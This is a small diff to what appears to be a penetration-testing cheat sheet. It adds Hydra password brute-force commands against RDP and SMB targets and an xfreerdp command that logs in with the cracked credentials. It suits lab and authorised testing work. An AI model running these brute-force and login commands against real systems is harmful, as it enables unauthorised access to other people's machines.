@@ -53,4 +53,10 @@ hydra -L <USER LIST> -P <PASSWORD LIST> ssh://<TARGET IP>
 ```bash
 hydra -L <USER LIST> -P <PASSWORD LIST> rdp://<TARGET IP>
 ```
-- Us
+- Use those credentials to RDP to target machine `xfreerdp /v:<target-IP> /u:<username> /p:<password>`
+
+#### Using Hydra for SMB
+```bash
+hydra -L <USER LIST> -P <PASSWORD LIST> smb://<TARGET IP>
+```
+
